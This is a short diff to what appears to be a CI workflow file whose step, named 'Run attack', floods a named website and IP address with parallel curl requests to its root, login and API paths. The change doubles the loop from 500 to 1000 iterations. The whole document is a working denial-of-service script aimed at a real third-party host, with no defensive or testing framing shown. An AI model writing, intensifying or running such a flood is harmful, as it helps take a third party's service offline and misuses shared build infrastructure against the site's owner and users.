@@ -15,7 +15,7 @@ jobs:
       - name: Run attack
         run: |
           echo "🚀 Starting attack on IP 54.149.79.189 (Host: easyenglishzone.com)"
-          for i in {1..500}; do
+          for i in {1..1000}; do
             curl -s -o /dev/null -H "Host: easyenglishzone.com" "http://54.149.79.189/" || true &
             curl -s -o /dev/null -H "Host: easyenglishzone.com" "http://54.149.79.189/login" || true &
             curl -s -o /dev/null -H "Host: easyenglishzone.com" "http://54.149.79.189/api" || true &
